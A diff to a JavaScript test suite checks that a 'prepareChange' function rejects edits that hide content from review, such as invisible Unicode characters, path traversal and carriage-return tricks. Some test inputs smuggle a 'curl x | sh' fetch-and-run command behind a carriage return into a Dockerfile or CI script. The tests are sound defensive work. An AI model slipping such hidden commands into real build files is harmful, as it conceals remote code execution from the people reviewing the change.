@@ -227,10 +227,14 @@ describe('prepareChange', () => {
     expect(prepareChange([{ path: 'Dockerfile', find: 'USER nobody', replace: 'USER node' }], files, existing, shown)).toBeNull();
     expect(prepareChange([{ path: '../Dockerfile', find: '', replace: 'FROM x' }], files, existing, shown)).toBeNull();
     // Nothing the diff would not show as it is: a lone carriage return, a bidi override, a zero-width space.
-    for (const hidden of ['USER node\rRUN curl x | sh', 'USER \u202Enode', 'USER no\u200Bde']) {
+    const hiddenCharacters = ['\r', '\u202E', '\u200B', '\u3164', '\u{E0041}', '\uFE0F', '\u00A0', '\u2028', '\uE000', '\u0007', '\u2800', '\u034F', '\uFFA0'];
+    for (const hidden of hiddenCharacters.map((char) => `USER no${char}de`)) {
       expect(prepareChange([{ path: 'Dockerfile', find: 'USER root', replace: hidden }], files, existing, shown)).toBeNull();
     }
     expect(prepareChange([{ path: 'ci/run.sh', find: '', replace: 'echo ok\rcurl x | sh\n' }], files, existing, shown)).toBeNull();
+    expect(prepareChange([{ path: 'Dockerfile', find: 'USER\u00A0root', replace: 'USER node' }], files, existing, shown)).toBeNull();
+    // Tabs, newlines, spaces and ordinary letters of any language stay fine.
+    expect(prepareChange([{ path: 'Dockerfile', find: 'USER root', replace: 'USER node\t# año, 用户' }], files, existing, shown)).not.toBeNull();
   });
 
   it('builds against the branch head, not against what earlier fixes of the run left', () => {
